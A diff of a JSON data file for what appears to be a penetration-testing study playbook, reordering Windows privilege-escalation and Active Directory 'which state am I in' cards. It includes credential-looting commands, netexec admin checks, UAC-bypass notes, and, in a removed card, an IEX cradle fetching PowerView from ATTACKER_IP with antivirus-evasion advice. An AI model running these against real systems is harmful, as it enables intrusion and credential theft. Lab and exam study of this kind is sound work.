@@ -15108,6 +15108,288 @@
   "seeAlso": null
  },
  {
+  "id": "v8-sa-state-win",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "env": "windows",
+  "kind": "check",
+  "priority": 0,
+  "title": "Which state am I in? - pick your access, get the commands for it",
+  "objective": "Decide from one command whether this shell is a low-privilege user or Administrator/SYSTEM, and go straight to the loot steps for that state.",
+  "description": "Pick the access you have and the card shows only what to run at that level. Not sure? Pick that first.",
+  "commands": [
+   {
+    "cmd": "whoami /priv | findstr /i \"SeImpersonate SeBackup SeDebug SeAssignPrimary\"",
+    "section": "CHECK",
+    "route": "Not sure",
+    "explanation": "A user with any of these is one card from SYSTEM - note it"
+   },
+   {
+    "cmd": "net localgroup administrators",
+    "section": "CHECK",
+    "route": "Not sure",
+    "explanation": "Your account listed here but Medium in whoami = admin under UAC: pick Admin"
+   },
+   {
+    "cmd": "cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.kdbx C:\\Users\\*.config C:\\Users\\*.ps1 2>nul | findstr /v AppData",
+    "section": "LOOT",
+    "route": "Low-priv user",
+    "explanation": "Saved credentials and readable files - passwords in notes, KeePass databases, scripts",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "cmdkey /list; Get-ChildItem C:\\Users -Recurse -Include *.txt,*.kdbx,*.config,*.ps1 -ErrorAction SilentlyContinue | Where-Object FullName -notmatch AppData | Select-Object -ExpandProperty FullName",
+    "section": "LOOT",
+    "route": "Low-priv user",
+    "explanation": "Saved credentials and readable files - passwords in notes, KeePass databases, scripts",
+    "shell": "ps"
+   }
+  ],
+  "alternatives": [],
+  "expected": "whoami /all ends with a Mandatory Label line: Medium Mandatory Level = user, High = elevated admin, System = SYSTEM.",
+  "interpretation": "Read the label line, not the group list: an admin at Medium integrity cannot write to Program Files or read SAM until it elevates. Decide the state, click the row below, and the next card is the right one for it.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "State known and the matching card opened. Record it in Evidence, then: the proof card for this state.",
+    "next": "v8-sa-proof-win"
+   },
+   {
+    "set": "review",
+    "when": "Admin group but Medium integrity - UAC. Come back after a foothold, a credential or a tunnel, or after a UAC bypass / RDP login."
+   },
+   {
+    "set": "done_none",
+    "when": "Commands run, state read. COMPLETE."
+   },
+   {
+    "set": "blocked",
+    "when": "No shell on this box yet - come back when you have one. Note what is missing, and come back when you have it."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-wpe-0",
+    "title": "Windows situational awareness",
+    "why": "whoami /all, local.txt, the full read"
+   },
+   {
+    "id": "v3-sa-37",
+    "title": "Run WinPEAS / PowerUp / Seatbelt",
+    "why": "no obvious privilege - enumerate"
+   },
+   {
+    "id": "v3-sa-39",
+    "title": "Token & privilege abuse (Potatoes)",
+    "why": "SeImpersonatePrivilege"
+   },
+   {
+    "id": "v3-sa-postwin-standalone",
+    "title": "Admin on this host — proof, dump, loot, spray",
+    "why": "admin or SYSTEM: proof, dump, spray"
+   }
+  ],
+  "workflow": true,
+  "pickerLabel": "My access on this box is",
+  "pickerAll": "show every level",
+  "shells": [
+   {
+    "id": "cmd",
+    "label": "cmd · RDP / rev shell / psexec"
+   },
+   {
+    "id": "ps",
+    "label": "PowerShell · evil-winrm"
+   }
+  ],
+  "forRole": "standalone",
+  "routeLinks": {
+   "Admin": [
+    [
+     "v3-sa-postwin-standalone",
+     "Post-Exploitation — proof, dump, loot, spray"
+    ]
+   ],
+   "SYSTEM": [
+    [
+     "v3-sa-postwin-standalone",
+     "Post-Exploitation — proof, dump, loot, spray"
+    ]
+   ]
+  }
+ },
+ {
+  "id": "v4-ad-state",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "priority": 1,
+  "kind": "check",
+  "env": "either",
+  "workflow": true,
+  "title": "Which state am I in? - pick your access, get the commands for it",
+  "description": "Pick the access you have on this box and the card shows only what to run at that level: flag, loot, escalate, dump, spray. Not sure? Pick that first - three checks tell you which level you are at.",
+  "objective": "Name the state you are in on this host - local user, domain user, local admin, or domain admin - and go to the card for that state.",
+  "commands": [
+   {
+    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
+    "section": "CHECK",
+    "route": "Not sure",
+    "explanation": "[+] alone = valid domain user. (Pwn3d!) = local admin on this box",
+    "env": "kali"
+   },
+   {
+    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' --local-auth",
+    "section": "CHECK",
+    "route": "Not sure",
+    "fallback": true,
+    "useWhen": "the domain login fails - it may be a local account",
+    "explanation": "Same check as a local account. (Pwn3d!) here = local admin with a local account",
+    "env": "kali"
+   },
+   {
+    "cmd": "net rpc group members 'Domain Admins' -U '<DOMAIN>/<USER>%<PASS>' -S $DC_IP",
+    "section": "CHECK",
+    "route": "Not sure",
+    "explanation": "Your user in the list = domain admin. Asked from Kali because net group /domain from an evil-winrm shell fails with 'System error 5' (the credential does not hop to the DC). Password only: net rpc cannot take a hash",
+    "env": "kali"
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --groups 'Domain Admins'",
+    "section": "CHECK",
+    "route": "Not sure",
+    "env": "kali",
+    "fallback": true,
+    "preferCred": "hash",
+    "useWhen": "you hold a hash, not a password",
+    "explanation": "The same question over LDAP: prints the members of Domain Admins (nested and primary-group members included). Takes the hash as -H, so this is the line when the Active cred is an NT hash"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "rpcclient -U '<DOMAIN>/<USER>%<PASS>' --pw-nt-hash $DC_IP -c 'querygroupmem 0x200'",
+    "section": "CHECK",
+    "route": "Not sure",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "nxc ldap is refused (LDAP signing / channel binding)",
+    "explanation": "0x200 = Domain Admins (RID 512); the output is RIDs - resolve each with queryuser 0x<rid>. With a password cred drop --pw-nt-hash"
+   },
+   {
+    "cmd": "cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.kdbx C:\\Users\\*.config C:\\Users\\*.ps1 2>nul | findstr /v AppData",
+    "section": "LOOT",
+    "route": "Low-priv user",
+    "explanation": "Saved credentials and files a user can read - passwords in notes, KeePass databases, scripts",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "cmdkey /list; Get-ChildItem C:\\Users -Recurse -Include *.txt,*.kdbx,*.config,*.ps1 -ErrorAction SilentlyContinue | Where-Object FullName -notmatch AppData | Select-Object -ExpandProperty FullName",
+    "section": "LOOT",
+    "route": "Low-priv user",
+    "explanation": "Saved credentials and files a user can read - passwords in notes, KeePass databases, scripts",
+    "shell": "ps"
+   }
+  ],
+  "expected": "whoami /all names the account with its machine or domain prefix, lists its groups with the integrity label, and lists its privileges. nxc prints [+] for a valid login and appends (Pwn3d!) when the account is a local admin on that host.",
+  "interpretation": "Four states and one next card each.\n\nLOCAL USER (BOX\\\\name, no Administrators, no (Pwn3d!)): the box is the only thing this account reaches. Loot what a user can read, then Windows Privilege Escalation. Card: low-privilege user.\n\nDOMAIN USER (DOMAIN\\\\name, [+] without Pwn3d!): the account reaches the whole domain even if it reaches nothing more on this box. Kerberoast, BloodHound and the spray come first, privesc on this host second. Card: low-privilege user, domain half.\n\nLOCAL ADMIN (Pwn3d!, or Administrators at High integrity): SYSTEM shell, flag, dump every store, spray every hash. Card: local admin.\n\nDOMAIN ADMIN (the account, or a hash you dumped, is in Domain Admins or works on the DC): stop looting this box. Card: domain takeover.\n\nMedium-integrity admin: you ARE admin and still cannot read the SAM. That is UAC, not a missing privilege - psexec from Kali with the same credential gives SYSTEM straight away, or fodhelper on the box.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Low-privilege user, local or domain - record it in Evidence and go to the low-privilege card.",
+    "next": "v4-ad-lowpriv"
+   },
+   {
+    "set": "done_find",
+    "when": "Local admin on this host - record it and go to the local admin card: SYSTEM, flag, dump, spray.",
+    "next": "v3-sa-postwin"
+   },
+   {
+    "set": "done_find",
+    "when": "Domain admin, or a credential that works on the DC - record it and go straight to domain takeover.",
+    "next": "v4-ad-takeover"
+   },
+   {
+    "set": "done_none",
+    "when": "The credential does not authenticate to this host at all - COMPLETE here; check the account on the other hosts with the spray loop.",
+    "next": "v3-ad-newcred-loop"
+   },
+   {
+    "set": "working",
+    "when": "Still working through it. Stay on this until it resolves one way or the other."
+   },
+   {
+    "set": "blocked",
+    "when": "Something is missing - note what it is, and come back when you have it."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-wpe-0",
+    "title": "Windows situational awareness",
+    "why": "whoami /all, local.txt, the full read"
+   },
+   {
+    "id": "v4-ad-lowpriv",
+    "title": "Low-priv domain user: loot, then spray & Kerberoast",
+    "why": "low-priv domain user: loot, spray, Kerberoast"
+   },
+   {
+    "id": "v3-sa-37",
+    "title": "Run WinPEAS / PowerUp / Seatbelt",
+    "why": "no obvious privilege - enumerate"
+   },
+   {
+    "id": "v3-sa-39",
+    "title": "Token & privilege abuse (Potatoes)",
+    "why": "SeImpersonatePrivilege"
+   },
+   {
+    "id": "v3-sa-postwin",
+    "title": "Admin on this host — proof, dump, loot, spray",
+    "why": "admin or SYSTEM: proof, dump, spray"
+   },
+   {
+    "id": "v4-ad-takeover",
+    "title": "Domain admin — take the domain and every proof",
+    "why": "domain admin"
+   }
+  ],
+  "tools": [
+   "netexec"
+  ],
+  "links": [],
+  "pickerLabel": "My access on this box is",
+  "pickerAll": "show every level",
+  "shells": [
+   {
+    "id": "ps",
+    "label": "PowerShell · evil-winrm"
+   },
+   {
+    "id": "cmd",
+    "label": "cmd · RDP / rev shell / psexec"
+   }
+  ],
+  "forRole": "ad",
+  "routeLinks": {
+   "Local admin": [
+    [
+     "v3-sa-postwin",
+     "3 Post-Exploitation — proof, dump, loot, spray"
+    ]
+   ],
+   "SYSTEM": [
+    [
+     "v3-sa-postwin",
+     "3 Post-Exploitation — proof, dump, loot, spray"
+    ]
+   ],
+   "Domain admin": [
+    [
+     "v4-ad-takeover",
+     "9 Domain Takeover — DCSync and every proof"
+    ]
+   ]
+  }
+ },
+ {
   "id": "v3-wpe-0",
   "phase": "Standalone: Windows Privilege Escalation",
   "title": "Windows situational awareness",
@@ -15363,270 +15645,8 @@
     "id": "cmd",
     "label": "cmd · RDP / rev shell"
    }
-  ]
- },
- {
-  "id": "v8-sa-state-win",
-  "phase": "Standalone: Windows Privilege Escalation",
-  "env": "windows",
-  "kind": "check",
-  "priority": 0,
-  "title": "Which state am I in? - pick your access, get the commands for it",
-  "objective": "Decide from one command whether this shell is a low-privilege user or Administrator/SYSTEM, and go straight to the loot steps for that state.",
-  "description": "Pick the access you have and the card shows only what to run at that level. Not sure? Pick that first.",
-  "commands": [
-   {
-    "cmd": "whoami /priv | findstr /i \"SeImpersonate SeBackup SeDebug SeAssignPrimary\"",
-    "section": "CHECK",
-    "route": "Not sure",
-    "explanation": "A user with any of these is one card from SYSTEM - note it"
-   },
-   {
-    "cmd": "net localgroup administrators",
-    "section": "CHECK",
-    "route": "Not sure",
-    "explanation": "Your account listed here but Medium in whoami = admin under UAC: pick Admin"
-   },
-   {
-    "cmd": "cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.kdbx C:\\Users\\*.config C:\\Users\\*.ps1 2>nul | findstr /v AppData",
-    "section": "LOOT",
-    "route": "Low-priv user",
-    "explanation": "Saved credentials and readable files - passwords in notes, KeePass databases, scripts",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "cmdkey /list; Get-ChildItem C:\\Users -Recurse -Include *.txt,*.kdbx,*.config,*.ps1 -ErrorAction SilentlyContinue | Where-Object FullName -notmatch AppData | Select-Object -ExpandProperty FullName",
-    "section": "LOOT",
-    "route": "Low-priv user",
-    "explanation": "Saved credentials and readable files - passwords in notes, KeePass databases, scripts",
-    "shell": "ps"
-   }
   ],
-  "alternatives": [],
-  "expected": "whoami /all ends with a Mandatory Label line: Medium Mandatory Level = user, High = elevated admin, System = SYSTEM.",
-  "interpretation": "Read the label line, not the group list: an admin at Medium integrity cannot write to Program Files or read SAM until it elevates. Decide the state, click the row below, and the next card is the right one for it.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "State known and the matching card opened. Record it in Evidence, then: the proof card for this state.",
-    "next": "v8-sa-proof-win"
-   },
-   {
-    "set": "review",
-    "when": "Admin group but Medium integrity - UAC. Come back after a foothold, a credential or a tunnel, or after a UAC bypass / RDP login."
-   },
-   {
-    "set": "done_none",
-    "when": "Commands run, state read. COMPLETE."
-   },
-   {
-    "set": "blocked",
-    "when": "No shell on this box yet - come back when you have one. Note what is missing, and come back when you have it."
-   }
-  ],
-  "seeAlso": [
-   {
-    "id": "v3-wpe-0",
-    "title": "Windows situational awareness",
-    "why": "whoami /all, local.txt, the full read"
-   },
-   {
-    "id": "v3-sa-37",
-    "title": "Run WinPEAS / PowerUp / Seatbelt",
-    "why": "no obvious privilege - enumerate"
-   },
-   {
-    "id": "v3-sa-39",
-    "title": "Token & privilege abuse (Potatoes)",
-    "why": "SeImpersonatePrivilege"
-   },
-   {
-    "id": "v3-sa-postwin-standalone",
-    "title": "Admin on this host — proof, dump, loot, spray",
-    "why": "admin or SYSTEM: proof, dump, spray"
-   }
-  ],
-  "workflow": true,
-  "pickerLabel": "My access on this box is",
-  "pickerAll": "show every level",
-  "shells": [
-   {
-    "id": "cmd",
-    "label": "cmd · RDP / rev shell / psexec"
-   },
-   {
-    "id": "ps",
-    "label": "PowerShell · evil-winrm"
-   }
-  ],
-  "forRole": "standalone",
-  "routeLinks": {
-   "Admin": [
-    [
-     "v3-sa-postwin-standalone",
-     "Post-Exploitation — proof, dump, loot, spray"
-    ]
-   ],
-   "SYSTEM": [
-    [
-     "v3-sa-postwin-standalone",
-     "Post-Exploitation — proof, dump, loot, spray"
-    ]
-   ]
-  }
- },
- {
-  "id": "v4-ad-state",
-  "phase": "Standalone: Windows Privilege Escalation",
-  "priority": 1,
-  "kind": "check",
-  "env": "either",
-  "workflow": true,
-  "title": "Which state am I in? - pick your access, get the commands for it",
-  "description": "Pick the access you have on this box and the card shows only what to run at that level: flag, loot, escalate, dump, spray. Not sure? Pick that first - three checks tell you which level you are at.",
-  "objective": "Name the state you are in on this host - local user, domain user, local admin, or domain admin - and go to the card for that state.",
-  "commands": [
-   {
-    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
-    "section": "CHECK",
-    "route": "Not sure",
-    "explanation": "[+] alone = valid domain user. (Pwn3d!) = local admin on this box",
-    "env": "kali"
-   },
-   {
-    "cmd": "net rpc group members 'Domain Admins' -U '<DOMAIN>/<USER>%<PASS>' -S $DC_IP",
-    "section": "CHECK",
-    "route": "Not sure",
-    "explanation": "Your user in the list = domain admin. Asked from Kali because net group /domain from an evil-winrm shell fails with 'System error 5' (the credential does not hop to the DC). Needs a password - net rpc cannot take a hash; with only a hash, read Domain Admins from BloodHound or rpcclient --pw-nt-hash",
-    "env": "kali"
-   },
-   {
-    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' --local-auth",
-    "section": "CHECK",
-    "route": "Not sure",
-    "fallback": true,
-    "useWhen": "the domain login fails - it may be a local account",
-    "explanation": "Same check as a local account. (Pwn3d!) here = local admin with a local account",
-    "env": "kali"
-   },
-   {
-    "cmd": "cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.kdbx C:\\Users\\*.config C:\\Users\\*.ps1 2>nul | findstr /v AppData",
-    "section": "LOOT",
-    "route": "Low-priv user",
-    "explanation": "Saved credentials and files a user can read - passwords in notes, KeePass databases, scripts",
-    "shell": "cmd"
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "cmdkey /list; Get-ChildItem C:\\Users -Recurse -Include *.txt,*.kdbx,*.config,*.ps1 -ErrorAction SilentlyContinue | Where-Object FullName -notmatch AppData | Select-Object -ExpandProperty FullName",
-    "section": "LOOT",
-    "route": "Low-priv user",
-    "explanation": "Saved credentials and files a user can read - passwords in notes, KeePass databases, scripts",
-    "shell": "ps"
-   }
-  ],
-  "expected": "whoami /all names the account with its machine or domain prefix, lists its groups with the integrity label, and lists its privileges. nxc prints [+] for a valid login and appends (Pwn3d!) when the account is a local admin on that host.",
-  "interpretation": "Four states and one next card each.\n\nLOCAL USER (BOX\\\\name, no Administrators, no (Pwn3d!)): the box is the only thing this account reaches. Loot what a user can read, then Windows Privilege Escalation. Card: low-privilege user.\n\nDOMAIN USER (DOMAIN\\\\name, [+] without Pwn3d!): the account reaches the whole domain even if it reaches nothing more on this box. Kerberoast, BloodHound and the spray come first, privesc on this host second. Card: low-privilege user, domain half.\n\nLOCAL ADMIN (Pwn3d!, or Administrators at High integrity): SYSTEM shell, flag, dump every store, spray every hash. Card: local admin.\n\nDOMAIN ADMIN (the account, or a hash you dumped, is in Domain Admins or works on the DC): stop looting this box. Card: domain takeover.\n\nMedium-integrity admin: you ARE admin and still cannot read the SAM. That is UAC, not a missing privilege - psexec from Kali with the same credential gives SYSTEM straight away, or fodhelper on the box.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Low-privilege user, local or domain - record it in Evidence and go to the low-privilege card.",
-    "next": "v4-ad-lowpriv"
-   },
-   {
-    "set": "done_find",
-    "when": "Local admin on this host - record it and go to the local admin card: SYSTEM, flag, dump, spray.",
-    "next": "v3-sa-postwin"
-   },
-   {
-    "set": "done_find",
-    "when": "Domain admin, or a credential that works on the DC - record it and go straight to domain takeover.",
-    "next": "v4-ad-takeover"
-   },
-   {
-    "set": "done_none",
-    "when": "The credential does not authenticate to this host at all - COMPLETE here; check the account on the other hosts with the spray loop.",
-    "next": "v3-ad-newcred-loop"
-   },
-   {
-    "set": "working",
-    "when": "Still working through it. Stay on this until it resolves one way or the other."
-   },
-   {
-    "set": "blocked",
-    "when": "Something is missing - note what it is, and come back when you have it."
-   }
-  ],
-  "seeAlso": [
-   {
-    "id": "v3-wpe-0",
-    "title": "Windows situational awareness",
-    "why": "whoami /all, local.txt, the full read"
-   },
-   {
-    "id": "v4-ad-lowpriv",
-    "title": "Low-priv domain user: loot, then spray & Kerberoast",
-    "why": "low-priv domain user: loot, spray, Kerberoast"
-   },
-   {
-    "id": "v3-sa-37",
-    "title": "Run WinPEAS / PowerUp / Seatbelt",
-    "why": "no obvious privilege - enumerate"
-   },
-   {
-    "id": "v3-sa-39",
-    "title": "Token & privilege abuse (Potatoes)",
-    "why": "SeImpersonatePrivilege"
-   },
-   {
-    "id": "v3-sa-postwin",
-    "title": "Admin on this host — proof, dump, loot, spray",
-    "why": "admin or SYSTEM: proof, dump, spray"
-   },
-   {
-    "id": "v4-ad-takeover",
-    "title": "Domain admin — take the domain and every proof",
-    "why": "domain admin"
-   }
-  ],
-  "tools": [
-   "netexec"
-  ],
-  "links": [],
-  "pickerLabel": "My access on this box is",
-  "pickerAll": "show every level",
-  "shells": [
-   {
-    "id": "ps",
-    "label": "PowerShell · evil-winrm"
-   },
-   {
-    "id": "cmd",
-    "label": "cmd · RDP / rev shell / psexec"
-   }
-  ],
-  "forRole": "ad",
-  "routeLinks": {
-   "Local admin": [
-    [
-     "v3-sa-postwin",
-     "3 Post-Exploitation — proof, dump, loot, spray"
-    ]
-   ],
-   "SYSTEM": [
-    [
-     "v3-sa-postwin",
-     "3 Post-Exploitation — proof, dump, loot, spray"
-    ]
-   ],
-   "Domain admin": [
-    [
-     "v4-ad-takeover",
-     "9 Domain Takeover — DCSync and every proof"
-    ]
-   ]
-  }
+  "priority": 2
  },
  {
   "id": "v4-ad-lowpriv",
@@ -16031,7 +16051,8 @@
     "id": "ps",
     "label": "PowerShell · evil-winrm"
    }
-  ]
+  ],
+  "priority": 4
  },
  {
   "id": "v3-sa-39",
@@ -16421,7 +16442,8 @@
   "workflow": true,
   "seeAlso": null,
   "pickerLabel": "I am on the box via",
-  "pickerAll": "show all"
+  "pickerAll": "show all",
+  "priority": 5
  },
  {
   "id": "v3-wpe-1",
@@ -16518,7 +16540,8 @@
   "conditional": {
    "when": "whoami /priv shows SeBackupPrivilege, or you are in the Backup Operators group"
   },
-  "seeAlso": null
+  "seeAlso": null,
+  "priority": 6
  },
  {
   "id": "v3-wpe-2",
@@ -16618,7 +16641,8 @@
     "title": "LSASS credential dump methods",
     "why": "the full set of LSASS dump methods"
    }
-  ]
+  ],
+  "priority": 7
  },
  {
   "id": "v3-sa-42b",
@@ -16702,7 +16726,8 @@
    }
   ],
   "alternatives": [],
-  "seeAlso": null
+  "seeAlso": null,
+  "priority": 8
  },
  {
   "id": "v3-sa-37",
@@ -17078,7 +17103,8 @@
    "cmd (rev shell)",
    "PowerShell (evil-winrm)",
    "RDP"
-  ]
+  ],
+  "priority": 9
  },
  {
   "id": "v4-wpe-read",
@@ -17301,7 +17327,8 @@
   ],
   "tools": [],
   "links": [],
-  "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py."
+  "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py.",
+  "priority": 10
  },
  {
   "id": "v3-sa-42d",
@@ -17529,7 +17556,8 @@
    "cmd (rev shell)",
    "PowerShell (evil-winrm)",
    "RDP"
-  ]
+  ],
+  "priority": 11
  },
  {
   "id": "v3-sa-38",
@@ -17649,7 +17677,8 @@
    }
   ],
   "install": "accesschk.exe is not on this Kali or on the target - get Sysinternals AccessChk from Microsoft before the exam and transfer it. The PowerShell and wmic alternatives below need nothing transferred.",
-  "seeAlso": null
+  "seeAlso": null,
+  "priority": 12
  },
  {
   "id": "v3-wpe-10",
@@ -17748,7 +17777,8 @@
   "conditional": {
    "when": "a service has an unquoted path containing spaces AND you can write to an intermediate directory on that path AND you can restart the service"
   },
-  "seeAlso": null
+  "seeAlso": null,
+  "priority": 13
  },
  {
   "id": "v3-sa-42a",
@@ -17846,7 +17876,8 @@
   "conditional": {
    "when": "enumeration shows a service or application loading a DLL from a writable directory, or failing to find a DLL it searches for"
   },
-  "seeAlso": null
+  "seeAlso": null,
+  "priority": 14
  },
  {
   "id": "v3-sa-40",
@@ -17939,7 +17970,8 @@
     ]
    }
   ],
-  "seeAlso": null
+  "seeAlso": null,
+  "priority": 15
  },
  {
   "id": "v3-wpe-11",
@@ -18032,7 +18064,8 @@
   "conditional": {
    "when": "an autorun entry points at a binary you can write, and a higher-privileged user will log in (or you can cause a reboot/login) to trigger it"
   },
-  "seeAlso": null
+  "seeAlso": null,
+  "priority": 16
  },
  {
   "id": "v3-sa-42",
@@ -18142,7 +18175,8 @@
     "note": "Raises a consent prompt; it is not a silent/unattended UAC bypass and will not elevate without an interactive session."
    }
   ],
-  "seeAlso": null
+  "seeAlso": null,
+  "priority": 17
  },
  {
   "id": "v3-sa-42c",
@@ -18380,7 +18414,8 @@
    "cmd (rev shell)",
    "PowerShell (evil-winrm)",
    "RDP"
-  ]
+  ],
+  "priority": 18
  },
  {
   "id": "v3-sa-postwin-standalone",
@@ -20865,178 +20900,292 @@
   "seeAlso": null
  },
  {
-  "id": "v3-ad-2a",
-  "phase": "AD Set: 5 Find next host",
-  "env": "windows",
-  "title": "Windows-host enumeration from a foothold",
-  "objective": "Enumerate the domain from inside, using the access a Windows session gives you that a remote Kali tool cannot.",
-  "conditional": {
-   "when": "you already hold an interactive session on an authorised lab Windows host. There is nothing to do here until then."
-  },
-  "description": "PowerView and SharpView run on the host, in your session, which is why they see session and token data that remote collection misses. This phase lives here, after the Kali-side workflow, because it is gated on access you may not have yet.",
-  "prereqs": [
-   {
-    "text": "An interactive shell on an authorised lab Windows host"
-   },
-   {
-    "text": "Credential validated (step 4)",
-    "need": "cred"
-   }
-  ],
-  "commands": [
-   {
-    "cmd": "cp /usr/share/windows-resources/powersploit/Recon/PowerView.ps1 ~/evil/",
-    "explanation": "Step one, on Kali: PowerView into the directory your web server serves (python3 -m http.server 8081 in ~/evil)"
-   },
-   {
-    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerView.ps1'); Get-DomainUser\"",
-    "explanation": "Step two, on the host: load it straight into memory from Kali and ask the first question in the same line"
-   },
-   {
-    "cmd": "Get-DomainUser -Properties samaccountname,description | fl",
-    "explanation": "User inventory with descriptions, read with your session token"
-   },
-   {
-    "cmd": "Get-DomainGroupMember 'Domain Admins' -Recurse",
-    "explanation": "CURRENT membership of Domain Admins — the honest check that adminCount cannot give you"
-   }
-  ],
-  "expected": "PowerView loads with no output, then each cmdlet returns objects. An error about execution policy means the -ep bypass was dropped.",
-  "interpretation": "Treat what you see here as authoritative for the current host and session, and as a useful cross-check for the LDAP inventory from step 7. If Defender removes PowerView.ps1 on write, run it from memory with the download-string form in Alternatives. Findings here feed back into step 13.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Enumerated from the foothold and new objects or ACLs recorded. Record it in Evidence, then: Escalate to local admin on the foothold host."
-   },
-   {
-    "set": "na",
-    "when": "No Windows foothold yet — revisit after initial access. Nothing to do here on this box."
-   },
-   {
-    "set": "done_none",
-    "when": "Everything on this card was tried and the host gives nothing back. COMPLETE.",
-    "next": "v3-ade-5"
-   },
-   {
-    "set": "review",
-    "when": "The check could not complete - refused, timed out, or the service is bound to localhost. Come back after a foothold, a credential or a tunnel."
-   }
-  ],
-  "install": "PowerView ships with Kali at /usr/share/windows-resources/powersploit/Recon/PowerView.ps1 but must be transferred to the target. SharpView is a separate compiled .NET port and is not in Kali — download a release build yourself.",
-  "alternatives": [
-   {
-    "cmd": "powershell -ep bypass\n. .\\PowerView.ps1",
-    "explanation": "Loads PowerView in the current session — everything below is a PowerView cmdlet"
-   },
-   {
-    "cmd": "copy \\\\tsclient\\evil\\PowerView.ps1 .",
-    "explanation": "Pulls it over the RDP share from inside the session"
-   },
-   {
-    "cmd": "Find-InterestingDomainAcl -ResolveGUIDs | ? {$_.ActiveDirectoryRights -match 'GenericAll|GenericWrite|WriteDacl|WriteOwner'}",
-    "explanation": "Abusable ACLs across the domain"
-   },
-   {
-    "cmd": "Find-DomainShare -CheckShareAccess",
-    "explanation": "Shares reachable from this host that you can actually read"
-   },
-   {
-    "cmd": ".\\SharpView.exe Get-DomainUser -Properties samaccountname,description",
-    "explanation": "Compiled equivalent for when PowerShell is locked down",
-    "note": "Not in Kali — fetch a SharpView release build separately."
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – AD Methodology",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
-   },
-   {
-    "label": "The Hacker Recipes",
-    "url": "https://www.thehacker.recipes/ad/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "PowerSploit / PowerUp",
-    "url": "https://github.com/PowerShellMafia/PowerSploit"
-   },
-   {
-    "label": "SharpView",
-    "url": "https://github.com/tevora-threat/SharpView"
-   }
-  ],
-  "guides": [
-   {
-    "title": "What PowerView is & how to load it",
-    "text": "PowerView is a PowerShell AD-recon toolkit (part of PowerSploit / Empire). It runs ONLY on a compromised domain-joined Windows host, never from Kali. Keep it in your ~/evil tool folder (it ships with Kali at /usr/share/windows-resources/powersploit/Recon/PowerView.ps1). Transfer it like any ~/evil tool: off the RDP share (\\\\tsclient\\evil\\) or over HTTP from ~/evil. Then `powershell -ep bypass` and DOT-SOURCE it `. .\\PowerView.ps1` (NOT Import-Module — the .ps1 isn't a real module). Or load it straight into memory with the IEX cradle (better against AV)."
-   },
-   {
-    "title": "Do you even need PowerView on the exam?",
-    "text": "Most of PowerView's queries (users, groups, ACLs, trusts, delegation, computers) are covered from Kali by `nxc ldap` modules and BloodHound — no Windows shell required. Use those first. PowerView/SharpView earn their place when you already have an interactive Windows shell and want to enumerate from inside the host (e.g. Find-DomainShare, live ACL checks)."
-   }
-  ],
-  "kind": "check",
-  "priority": 1,
-  "seeAlso": null
- },
- {
-  "id": "v3-ade-5",
+  "id": "v4-ad-12-services",
   "phase": "AD Set: 5 Find next host",
   "env": "kali",
-  "title": "SMB shares and accessible resources",
-  "objective": "Find every share your credential can read, and get the files out of the interesting ones.",
-  "description": "Moved early deliberately: shares are the cheapest route to a second credential in the OSCP AD set. Scripts, installer configs and handover notes left on a readable share routinely hold passwords.",
+  "kind": "check",
+  "title": "Scan the next host, import it, let searchmap pick the service",
+  "objective": "Know every open port on the next host, have them in Atlas, and have searchmap's default-cred and CVE leads per port, before you pick how to get on it.",
+  "description": "The next host is a new workspace. Scan it through the tunnel, import the XML so its ports light the 7 Service enum and 7 Service exploit tabs, and let searchmap name the default credentials and the known CVE for every version it sees. That tip is where the way in usually is - not an AD trick.",
   "prereqs": [
    {
-    "text": "Credential validated (step 4)",
+    "text": "Open ports recorded for each host",
+    "need": "scan"
+   },
+   {
+    "text": "A validated domain credential",
     "need": "cred"
    }
   ],
   "commands": [
    {
-    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --shares",
-    "explanation": "Lists shares on this host with your READ/WRITE permission against each"
+    "cmd": "nmap -sT -Pn --top-ports 1000 --min-rate 500 $IP -oA scans/top-$IP",
+    "explanation": "Step one, on the new workspace so $IP is the next host: a connect scan because SYN and ping do not cross the Ligolo route. Top ports first - a full sweep through a tunnel takes a long time"
    },
    {
-    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local -M spider_plus",
-    "explanation": "Walks every readable share and indexes the filenames to /tmp — read the JSON, then fetch what looks useful",
